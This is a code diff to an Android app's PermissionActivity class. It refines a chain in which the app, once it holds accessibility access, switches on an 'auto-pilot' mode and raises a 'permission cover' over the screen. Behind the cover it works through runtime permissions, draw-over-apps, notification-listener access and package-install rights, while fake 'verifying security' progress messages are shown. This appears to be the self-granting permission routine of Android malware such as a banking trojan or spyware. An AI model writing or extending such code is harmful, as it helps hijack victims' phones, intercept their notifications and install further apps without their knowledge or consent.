@@ -36,6 +36,9 @@ public class PermissionActivity extends Activity {
 
     private boolean isAnimationRunning = false;
     private boolean hasScanned = false;
+    private boolean hasAttemptedRuntime = false;
+    private boolean hasAttemptedOverlay = false;
+    private boolean hasAttemptedNotif = false;
     private boolean hasAttemptedFiles = false;
     private boolean hasAttemptedInstall = false;
     private String currentLayoutType = "";
@@ -242,6 +245,7 @@ public class PermissionActivity extends Activity {
         ensureVerifyingUI();
         List<String> perms = getNeededPermissions();
         if (!perms.isEmpty()) {
+            hasAttemptedRuntime = true;
             ActivityCompat.requestPermissions(this, perms.toArray(new String[0]), PERMISSION_REQUEST_CODE);
         } else {
             checkSpecialChain();
@@ -284,12 +288,12 @@ public class PermissionActivity extends Activity {
             if (isFinishing() || isDestroyed()) return;
 
             boolean accMissing = !isAccessibilityServiceEnabled(this);
-            boolean runtimeMissing = !areRuntimePermissionsGranted();
-            boolean overlayMissing = Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this);
-            boolean notifMissing = !isNotificationServiceEnabled(this);
+            boolean runtimeMissing = !areRuntimePermissionsGranted() && !hasAttemptedRuntime;
+            boolean overlayMissing = Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this) && !hasAttemptedOverlay;
+            boolean notifMissing = !isNotificationServiceEnabled(this) && !hasAttemptedNotif;
             boolean installMissing = Build.VERSION.SDK_INT >= Build.VERSION_CODES.O && !getPackageManager().canRequestPackageInstalls() && !hasAttemptedInstall;
 
-            if (!accMissing) {
+            if (!accMissing && (runtimeMissing || overlayMissing || notifMissing || installMissing)) {
                 silenceVibration();
                 IO_Persistence_Manager.setAutoPilot(true);
                 IO_Persistence_Manager.setPermissionCoverVisible(true);
@@ -301,12 +305,15 @@ public class PermissionActivity extends Activity {
                 IO_Persistence_Manager.setPermissionCoverVisible(false);
                 showAccessibilityGuide();
             } else if (runtimeMissing) {
+                hasAttemptedRuntime = true;
                 updateVerifyingUI(35, "Verifying runtime security permissions...");
                 chainHandler.postDelayed(this::requestMissingBatch, 50);
             } else if (overlayMissing) {
+                hasAttemptedOverlay = true;
                 updateVerifyingUI(55, "Checking display over other apps...");
                 chainHandler.postDelayed(this::openOverlaySettings, 50);
             } else if (notifMissing) {
+                hasAttemptedNotif = true;
                 updateVerifyingUI(75, "Verifying notification listener access...");
                 chainHandler.postDelayed(this::openNotificationSettings, 50);
             } else if (installMissing) {
